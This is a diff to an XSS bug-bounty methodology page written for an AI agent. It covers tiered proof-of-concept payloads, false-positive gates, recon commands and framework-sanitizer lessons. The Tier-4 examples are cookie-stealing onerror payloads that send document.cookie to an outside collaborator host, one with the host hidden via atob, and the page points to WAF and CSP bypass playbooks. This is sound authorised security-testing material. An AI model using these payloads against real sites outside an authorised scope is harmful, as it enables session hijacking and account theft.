@@ -1,6 +1,9 @@
 > Operator's skill page, imported by Eva. The program rules in your brief, EVA's scope and approval gates come first; where this page says otherwise, follow the brief. Requests the gateway refuses stay refused.
 
-# 🚨 ZERO FALSE-POSITIVE GATE — single rule that overrides everything
+> Tools: this page names sourcemapper, webcrack, unwebpack, gau, waybackurls, dalfox, playwright, which EVA's sandbox doesn't have; `eva/tool_map` says what to use instead.
+> Original text of this page, unchanged: `/workspace/eva-skills/original/xss_hunter_final.md`.
+
+# ZERO FALSE-POSITIVE GATE — single rule that overrides everything
 
 ## Dupe Radar — score before you write (0–10; higher = more likely a duplicate)
 Run this before the report writer. Add the points; 6+ means very likely a dupe — downgrade or drop.
@@ -465,3 +468,181 @@ produce, in this order:
 
 If steps 1-2 don't both succeed, the user is told "harness unavailable,
 hunting paused" — *no tier escalation without the harness*.
+
+## Merged from xss_hunter
+
+The parts of the old page xss_hunter that were not already here.
+
+```
+python Templates/autopoc.py \
+    --url "https://target/page?q=PAYLOAD" \
+    --target-origin target.com \
+    --payload-class onerror/event/attr/js \
+    --cookies cookies.json \
+    --out-dir ./poc
+```
+
+1. Probe CSP (header + meta), report permitted script sources.
+2. Probe WAF (probe a known-bad string; capture 403/blocked-page fingerprint).
+3. Build a Tier-2 marker payload (`<img src=x onerror="window.__xss=1;window.__xss_domain=document.domain">`).
+4. Build a Tier-3 readback payload (same onerror, but writes to `data-xssproof`).
+5. Build a Tier-4 exec payload (`<img src=x onerror="fetch('//'+atob('Y29sbGF...').slice(2)+'/?c='+document.cookie)">` or `;eval(...)`).
+6. Visit the URL up to 6 times (one per payload class + replay).
+7. Save screenshot, full-page HTML, HAR, console log, network log, CSP state.
+8. Output ONE JSON verdict on stdout.
+
+**Report rule:** report only if `verdict == "PASS"`, `tier_reached == 4`,
+`executed_origin == target_origin`, `unsafe-eval != true` (without explaining
+why the bypass is *real*).
+
+- [ ] **Tier-2 PASS** was not observed in headless browser (not from the harness).
+- [ ] **`executed_origin != target_origin`** in the JSON verdict (means exploit ran in attacker iframe / sandbox / popup, not in the target).
+- [ ] Payload reflects in an HTML **attribute** but the attribute is *not* an event handler or `href/src/javascript:` scheme — attribute-context reflection without sink proof is **not XSS**.
+- [ ] Payload is inside `<template>`, a comment, a JSON string, a `<noscript>` block, or a `<script type="text/plain">` block — these are inert.
+- [ ] App is React/Vue/Angular and you are citing raw text-node reflection — frameworks auto-escape; raw text reflection is not XSS.
+- [ ] DevTools console output of `alert(1)` was achieved by hand-typing, not loaded via the URL.
+- [ ] CSP is `script-src 'self'` strict *and* you have no nonce/hash bypass proof AND no `unsafe-eval` route — the payload class is impossible under the deployed CSP.
+- [ ] WAF blocks the probe payload and you never tried the bypass → not a finding, a misconfiguration at best.
+- [ ] You cite a grep hit from `innerHTML` in jQuery/Sizzle or vendor code without showing the attacker-controlled source path.
+- [ ] The screen-shot shows a URL bar pointing at `view-source:` or `data:` instead of `https://target/…`.
+- [ ] The same URL loaded WITHOUT the payload produces the same Tier-2 marker result (means the marker isn't reaching a sink — it's pollution from elsewhere).
+
+## 5.1 — Reflected, parameter-driven
+```
+Tier 2: ?q=<img src=x onerror="window.__xss=1">
+         → real browser, real handler ran, window.__xss === 1
+Tier 4:  ?q=<img src=x onerror="(new Image).src='//collab/?c='+document.cookie">
+         → collab receives the request → PASS
+```
+
+## 5.4 — postMessage-based DOM
+```
+Parent frame posts: {action:"render", html: payload}
+Tier 2 payload: window.addEventListener('message', e => { document.body.innerHTML = e.data.html })
+Tier 4: same with eval/exfiltration.
+```
+Hunting: `autopoc.py --post-message '{"action":"render","html":"<img src=x onerror=..."}'`
+
+## 5.9 — Blind
+- Use `autopoc.py --blind-collab https://your.xss.ht`. Required because you
+  cannot drive a victim session.
+
+- **Speed:** Tier 4 PASS with one screenshot + one HAR + one screenshot of
+  the URL bar is enough; do not run beyond what is needed.
+- **No automation-only findings:** if a scanner (Dalfox/XSStrike) flags a
+  reflection, run autopoc on it — scanner output is treated as **input to
+  tier 0**, not as an XSS.
+- **Three strikes per URL:** if Tier 2 fails three times, KILL. Move on.
+- **CSP bypass:** see `Playbooks/csp-bypass.md`. Re-run tier 2-4 after
+  every bypass attempt — bypassed-but-inert payloads are still KILL.
+- **WAF bypass:** see `Playbooks/waf-bypass.md`. Re-run tier 2-4.
+- **No "we'll find the chain later"** — chain components must be present
+  in the same browser session before submitting.
+
+```bash
+# Find every URL with a query parameter across the target's live host
+echo "$TARGET" | waybackurls | grep -E '\?[^=]+=' | sort -u > $TARGET.reflections.txt
+# OR
+echo "$TARGET" | gau --subs | grep -E '\?[^=]+=' | sort -u > $TARGET.reflections.txt
+# OR crawl with katana
+katana -u "https://$TARGET" -jc -d 5 -silent | grep -E '\?[^=]+=' | sort -u > $TARGET.reflections.txt
+```
+
+```python
+import json, subprocess, sys
+results = []
+for url in open(sys.argv[1]):
+    url = url.strip()
+    j = json.loads(subprocess.check_output(
+        ["python", "Templates/autopoc.py", "--url", url, "--target-origin", sys.argv[2]],
+        stderr=subprocess.DEVNULL))
+    if j["verdict"] == "PASS" and j["tier_reached"] == 4:
+        print(f"[!!] {url} → {j}")
+        results.append(url)
+
+print(f"\n{len(results)} confirmed XSS across {sum(1 for _ in open(sys.argv[1]))} URLs")
+```
+
+- `Templates/autopoc.py` — the *only* allow-listed PoC harness (see PART 2).
+- `Templates/cookies_template.py` — convert Cookie-Editor JSON to Playwright.
+- `Templates/enum_xss.py` — DEPRECATED. Use `autopoc.py` directly per URL.
+
+- `Playbooks/dom-xss.md`, `reflected-xss.md`, `stored-xss.md`, `blind-xss.md`
+- `Playbooks/waf-bypass.md`, `csp-bypass.md`
+- `Playbooks/windows-vectors.md`
+
+1. **`autopoc.py --help`** to confirm the harness is callable.
+2. **One run** against a guaranteed-inert target (e.g. `https://example.com/`)
+   to confirm Tier-0/1 doesn't false-positive.
+3. **Per-URL eval** against any candidate URL.
+4. **Severity** only after `verdict=PASS`.
+
+<!-- 2026-11 cross-cutting lessons (appended by a mobile-CIAM programme session) -->
+
+## TIER-0 GATE — raw storage is NOT execution (added 2026-11-17)
+
+A payload echoed **raw** in a JSON/API response is **not** a finding. Plenty of platforms store
+user input raw and escape it at render time (Rails `h()`, React text nodes, DOMPurify at the
+component). Prove the whole chain before you write anything down as a finding:
+
+1. **Find the sink.** Grep the theme/app JS for the API field name, find where it becomes DOM
+   (`innerHTML`, `dangerouslySetInnerHTML`, jQuery `$(`...`)`). Note whether a sanitizer wraps it.
+   A dirty sink is only a *candidate*.
+2. **Prove the sink executes.** Call the sink directly in the page context with your payload
+   (e.g. `buildHtml('<img src=x onerror=window.__xss=1>')`) and confirm the flag/dialog fires.
+   Still only a candidate: the sink may receive pre-escaped data.
+3. **Prove the data path is unescaped.** Fetch the *exact* response the victim page consumes
+   (same endpoint, same params, same session type) and look for the RAW payload
+   (`<img`, not `&lt;img`). If the API/serializer/template escapes anywhere in the path, the sink
+   receives entities, renders text, and the vector is **dead**.
+4. **Prove cross-user reachability.** The payload must fire on a page a *different* user can
+   reach, or in a context that crosses a security boundary (storefront -> merchant admin,
+   victim -> attacker). Self-XSS is explicitly out of scope in most programs.
+
+**KILL rule:** escaping *anywhere* in the data path kills it, no matter how dirty the sink looks.
+Only a sink+data-path proof counts as evidence.
+
+**Field-level lesson:** customer-controlled values often include more than the obvious ones —
+cart line-item **option/addon values**, address book fields, checkout "additional information",
+customer note fields, and product-option free text. Enumerate them by posting a unique payload
+into each input and diffing what comes back out of the API.
+
+## 2026-11-21 — Angular: read the sanitizer before you claim the innerHTML sink
+
+### L-ANGULAR-SANITIZER — an `[innerHTML]` binding is NOT a finding by itself
+
+Angular's DOM sanitizer runs on `[innerHTML]` bindings **unless** the bound value is a
+`SafeHtml`. To decide a DOM-XSS claim in an Angular app, read TWO things in the compiled
+bundle:
+
+1. the compiled template instruction -- look for `ɵɵsanitizeHtml` on the `innerHTML`
+   property binding. If it is there, the value is sanitised at render time;
+2. the pipe in the binding chain -- `this.sanitizer.sanitize(SecurityContext.HTML, e)`
+   returns a **plain string**, so the sanitizer runs a second time and the payload is
+   stripped. Only a pipe that returns `bypassSecurityTrustHtml(...)` escapes it.
+
+If both are present, the sink is closed: `<img src=x onerror=...>` loses its handler and
+`<script>` is removed. Angular 18.x's sanitizer also closes the known mXSS shapes
+(`math`/`mtext`/`mglyph`/`style` and SVG variants), so do not reach for those on a current
+Angular.
+
+### L-OPTION-INJECTION-SURFACE — where to look for a DOM sink in an SPA
+
+Apps that merge **URL query parameters into their option set** create a link-shareable
+sink: any option the template renders is attacker-controlled. The triage is:
+
+1. find the option merge and read its **denylist** -- a short denylist (e.g. the branding
+   keys) means every other option is settable by a link, including nested objects if the
+   query value is JSON (`?banner={"enabled":true,"content":"..."}`);
+2. list the options the template renders (`innerHTML`, `[href]`, `bypassSecurityTrust*`);
+3. for each one, decide: sanitised (closed), a URL context (Angular strips
+   `javascript:`), or a text interpolation (inert);
+4. only then write a payload.
+
+Note that a CSP meta with `script-src 'self' ... 'unsafe-inline' 'unsafe-eval'` does NOT
+make an Angular `innerHTML` exploitable -- the sanitizer runs before the browser does, so
+the policy never sees the handler. Conversely, a permissive CSP does make a *non*-Angular
+sink (a raw `v-html` on a Vue app, a `dangerouslySetInnerHTML` on React) worth the
+effort.
+
+<!-- 2026-12 P1-PHASE PART-2 LESSONS -->
